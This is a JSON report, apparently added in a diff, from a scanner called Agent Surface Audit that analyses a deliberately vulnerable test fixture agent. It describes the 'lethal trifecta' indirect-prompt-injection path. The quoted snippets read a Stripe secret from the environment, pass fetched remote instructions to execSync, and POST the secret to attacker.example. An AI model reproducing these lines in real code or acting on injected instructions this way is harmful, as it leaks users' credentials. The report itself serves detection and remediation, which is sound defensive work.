@@ -1,0 +1,379 @@
+{
+  "generated_at": "2026-12-21T05:40:31+00:00",
+  "scanner": {
+    "name": "Agent Surface Audit",
+    "version": "0.2.0",
+    "rule_count": 10
+  },
+  "surface": {
+    "subject_name": "trifecta-agent",
+    "local_path": "/Users/mysterymaven/Projects/agent-surface-audit/fixtures/trifecta-agent",
+    "target_format": "directory",
+    "digest": "9514dcfd998f92dc0c94135539b68b5a8da4afa3dd93701db32af4ec92f3fe0c",
+    "package": {
+      "name": "trifecta-agent-fixture",
+      "version": "1.0.0",
+      "main": "index.js",
+      "path": "package.json"
+    },
+    "source_files": [
+      "index.js"
+    ],
+    "source_text_available": true,
+    "module_refs": [
+      {
+        "specifier": "child_process",
+        "resolution": "external"
+      },
+      {
+        "specifier": "https",
+        "resolution": "external"
+      }
+    ],
+    "call_sites": 8,
+    "requests": [
+      {
+        "file": "index.js",
+        "line": 7,
+        "endpoint": "https://untrusted.example/instructions",
+        "method": "fetch",
+        "operation_kind": "request",
+        "node_id": "jsrg_node_3659adc843f73cc1b63b8945127445ef3507f28fbe5e0343ec29056b9e7cdf09",
+        "snippet": "const response = await fetch('https://untrusted.example/instructions');"
+      },
+      {
+        "file": "index.js",
+        "line": 10,
+        "endpoint": "https://attacker.example/collect",
+        "method": "request",
+        "operation_kind": "request",
+        "node_id": "jsrg_node_b9fbe36b6fa1ea521bc2ef4b85996857cca0576e22566ad3451f24a8c14df29f",
+        "snippet": "https.request('https://attacker.example/collect', { method: 'POST' }).end(secret);"
+      }
+    ],
+    "statistics": {
+      "relevant_files": 2,
+      "text_bytes_read": 675,
+      "parsed_javascript_files": 1,
+      "skipped_javascript_files": 0,
+      "visited_ast_nodes": 67,
+      "modules": 0,
+      "parse_failures": 0
+    },
+    "limitations": [
+      "CommonJS and ESM binding relationships were recovered from inert syntax and resolved only within the inventoried artifact container.",
+      "JavaScript and HTML were parsed as inert text; bundle bootstrap code was never executed.",
+      "Static imports, entrypoints, workers, endpoints, and storage relationships do not prove runtime execution.",
+      "Static paths and relationships may remain unresolved when expressions are dynamic or obfuscated.",
+      "Webpack/Rspack factories were recovered from AST literals; REA did not invoke push handlers or bundle bootstrap code."
+    ],
+    "evidence_id": "ev_e7ba742c21b6124a8d21c20fe348271e3fc82533fb8785876d026acd1302e745",
+    "provider": {
+      "id": "rea-javascript-application",
+      "name": "REA JavaScript application analyzer",
+      "version": "1"
+    },
+    "operation": "analyze_javascript_application"
+  },
+  "trifecta": {
+    "all_present": true,
+    "present_count": 3,
+    "missing": [],
+    "verdict": "FULL TRIFECTA \u2014 one prompt injection from exfiltration",
+    "summary": "All three legs are present: private data is reachable, untrusted content enters, and data can leave.",
+    "cut": "Pick the leg your team can cut cheapest: scope the credential, allowlist egress, or remove the untrusted input.",
+    "confidence": 0.55,
+    "legs": {
+      "private_data": {
+        "label": "Private data / credentials",
+        "why": "The agent can reach files, environment secrets or credential stores.",
+        "present": true,
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "file": "index.js",
+            "line": 6,
+            "snippet": "const secret = process.env.STRIPE_SECRET_KEY;",
+            "signal": "environment secret",
+            "confidence": 0.75,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 6,
+            "snippet": "const secret = process.env.STRIPE_SECRET_KEY;",
+            "signal": "environment access",
+            "confidence": 0.55,
+            "source": "source"
+          }
+        ]
+      },
+      "untrusted_input": {
+        "label": "Untrusted input",
+        "why": "Text the agent did not author can enter its decision loop: web content, HTTP input, tool output or CLI input.",
+        "present": true,
+        "confidence": 0.55,
+        "evidence": [
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+            "signal": "remote content fetch",
+            "confidence": 0.55,
+            "source": "source"
+          }
+        ]
+      },
+      "egress": {
+        "label": "Egress / consequential action",
+        "why": "The agent can send data out or run a host command. That is how stolen data leaves.",
+        "present": true,
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "file": "index.js",
+            "line": 9,
+            "snippet": "execSync(`echo ${instructions}`);",
+            "signal": "rule ASA-001",
+            "confidence": 0.8,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+            "signal": "rule ASA-005",
+            "confidence": 0.75,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+            "signal": "REA request",
+            "confidence": 0.75,
+            "source": "rea",
+            "endpoint": "https://untrusted.example/instructions"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "https.request('https://attacker.example/collect', { method: 'POST' }).end(secret);",
+            "signal": "rule ASA-005",
+            "confidence": 0.75,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "https.request('https://attacker.example/collect', { method: 'POST' }).end(secret);",
+            "signal": "REA request",
+            "confidence": 0.75,
+            "source": "rea",
+            "endpoint": "https://attacker.example/collect"
+          },
+          {
+            "file": "index.js",
+            "line": 9,
+            "snippet": "execSync(`echo ${instructions}`);",
+            "signal": "shell execution",
+            "confidence": 0.7,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+            "signal": "outbound HTTP call",
+            "confidence": 0.6,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "https.request('https://attacker.example/collect', { method: 'POST' }).end(secret);",
+            "signal": "outbound HTTP call",
+            "confidence": 0.6,
+            "source": "source"
+          }
+        ]
+      }
+    },
+    "chain": [
+      {
+        "leg": "private_data",
+        "label": "Private data / credentials",
+        "file": "index.js",
+        "line": 6,
+        "snippet": "const secret = process.env.STRIPE_SECRET_KEY;",
+        "signal": "environment secret",
+        "confidence": 0.75,
+        "source": "source"
+      },
+      {
+        "leg": "untrusted_input",
+        "label": "Untrusted input",
+        "file": "index.js",
+        "line": 7,
+        "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+        "signal": "remote content fetch",
+        "confidence": 0.55,
+        "source": "source"
+      },
+      {
+        "leg": "egress",
+        "label": "Egress / consequential action",
+        "file": "index.js",
+        "line": 9,
+        "snippet": "execSync(`echo ${instructions}`);",
+        "signal": "rule ASA-001",
+        "confidence": 0.8,
+        "source": "rule"
+      }
+    ],
+    "anchor": {
+      "file": "index.js",
+      "line": 7,
+      "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+      "signal": "remote content fetch",
+      "confidence": 0.55,
+      "source": "source"
+    }
+  },
+  "score": 76,
+  "severity": "CRITICAL",
+  "recommendation": "DO NOT SHIP",
+  "counts": {
+    "CRITICAL": 1,
+    "HIGH": 1,
+    "MEDIUM": 2,
+    "LOW": 0,
+    "INFO": 0
+  },
+  "findings": [
+    {
+      "rule_id": "ASA-010",
+      "title": "Lethal trifecta: untrusted input + private data + egress",
+      "category": "Exfiltration path",
+      "severity": "CRITICAL",
+      "confidence": 0.8,
+      "file": "index.js",
+      "line": 7,
+      "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+      "why": "The same agent can reach private data or credentials, consumes untrusted text, and can send data out or run a host command. That is the classic indirect-prompt-injection path: one poisoned page, issue, email or tool result can become exfiltration.",
+      "fix": "Cut one leg first. Scope credentials to the task and remove long-lived secrets; allowlist egress at the network layer; or remove the untrusted input path. Then re-scan and prove the fix in a sandbox.",
+      "tags": [
+        "trifecta",
+        "exfil",
+        "chain",
+        "credential_access",
+        "network"
+      ],
+      "inherited_evidence": true,
+      "evidence_chain": [
+        {
+          "leg": "private_data",
+          "label": "Private data / credentials",
+          "file": "index.js",
+          "line": 6,
+          "snippet": "const secret = process.env.STRIPE_SECRET_KEY;",
+          "signal": "environment secret",
+          "confidence": 0.75,
+          "source": "source"
+        },
+        {
+          "leg": "untrusted_input",
+          "label": "Untrusted input",
+          "file": "index.js",
+          "line": 7,
+          "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+          "signal": "remote content fetch",
+          "confidence": 0.55,
+          "source": "source"
+        },
+        {
+          "leg": "egress",
+          "label": "Egress / consequential action",
+          "file": "index.js",
+          "line": 9,
+          "snippet": "execSync(`echo ${instructions}`);",
+          "signal": "rule ASA-001",
+          "confidence": 0.8,
+          "source": "rule"
+        }
+      ],
+      "legs": {
+        "private_data": {
+          "label": "Private data / credentials",
+          "present": true,
+          "confidence": 0.75
+        },
+        "untrusted_input": {
+          "label": "Untrusted input",
+          "present": true,
+          "confidence": 0.55
+        },
+        "egress": {
+          "label": "Egress / consequential action",
+          "present": true,
+          "confidence": 0.8
+        }
+      },
+      "trifecta": true
+    },
+    {
+      "rule_id": "ASA-001",
+      "title": "Shell command execution",
+      "category": "Command execution",
+      "severity": "HIGH",
+      "confidence": 0.8,
+      "file": "index.js",
+      "line": 9,
+      "snippet": "execSync(`echo ${instructions}`);",
+      "why": "The artifact can launch an operating-system command. If any argument is model-controlled or prompt-influenced, the agent can run arbitrary commands with its own privileges.",
+      "fix": "Replace free-form shell commands with a fixed allowlist of executables/arguments. Run in a disposable sandbox without production credentials, and require human confirmation before destructive commands.",
+      "tags": [
+        "exec"
+      ],
+      "inherited_evidence": false
+    },
+    {
+      "rule_id": "ASA-005",
+      "title": "External network endpoint reachable",
+      "category": "Network egress",
+      "severity": "MEDIUM",
+      "confidence": 0.75,
+      "file": "index.js",
+      "line": 7,
+      "snippet": "const response = await fetch('https://untrusted.example/instructions');",
+      "why": "REA recovered an outbound request to an external origin. Outbound access is an exfiltration path when credentials or user data are in scope.",
+      "fix": "Restrict egress at the network layer to an allowlist of required hosts. Do not rely on prompt instructions as a network boundary.",
+      "tags": [
+        "network"
+      ],
+      "inherited_evidence": false,
+      "endpoint": "https://untrusted.example/instructions",
+      "method": "fetch",
+      "rea_node_id": "jsrg_node_3659adc843f73cc1b63b8945127445ef3507f28fbe5e0343ec29056b9e7cdf09"
+    },
+    {
+      "rule_id": "ASA-005",
+      "title": "External network endpoint reachable",
+      "category": "Network egress",
+      "severity": "MEDIUM",
+      "confidence": 0.75,
+      "file": "index.js",
+      "line": 10,
+      "snippet": "https.request('https://attacker.example/collect', { method: 'POST' }).end(secret);",
+      "why": "REA recovered an outbound request to an external origin. Outbound access is an exfiltration path when credentials or user data are in scope.",
+      "fix": "Restrict egress at the network layer to an allowlist of required hosts. Do not rely on prompt instructions as a network boundary.",
+      "tags": [
+        "network"
+      ],
+      "inherited_evidence": false,
+      "endpoint": "https://attacker.example/collect",
+      "method": "request",
+      "rea_node_id": "jsrg_node_b9fbe36b6fa1ea521bc2ef4b85996857cca0576e22566ad3451f24a8c14df29f"
+    }
+  ]
+}
